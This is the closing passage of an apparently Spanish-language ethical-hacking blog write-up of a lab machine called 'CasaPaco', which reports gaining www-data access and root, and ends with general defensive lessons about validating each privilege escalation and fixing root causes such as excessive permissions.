+<blockquote><strong>CasaPaco resuelta.</strong> Acceso inicial <code>www-data</code>, escalada a EUID <code>0</code> y ambas flags recuperadas.</blockquote><h2>Aprendizajes y defensa</h2><p>El reconocimiento sirve para formular hipótesis, no para asumir vulnerabilidades por el mero hecho de encontrar un servicio. Cada salto de privilegios debe validarse con evidencias y contextualizarse. Las mitigaciones deben corregir la causa raíz: exposición de información, uso inseguro de intérpretes, permisos excesivos o ejecución privilegiada de contenido modificable.</p><p><strong>Estado:</strong> máquina resuelta en laboratorio autorizado. Informe ampliado sobre las notas originales.</p></main><footer><strong>&lt;Franky<span>HE</span>/&gt;</strong><p>Hacking ético y aprendizaje práctico · FrankyHE</p></footer><script src="../assets/app.js"></script></body></html>
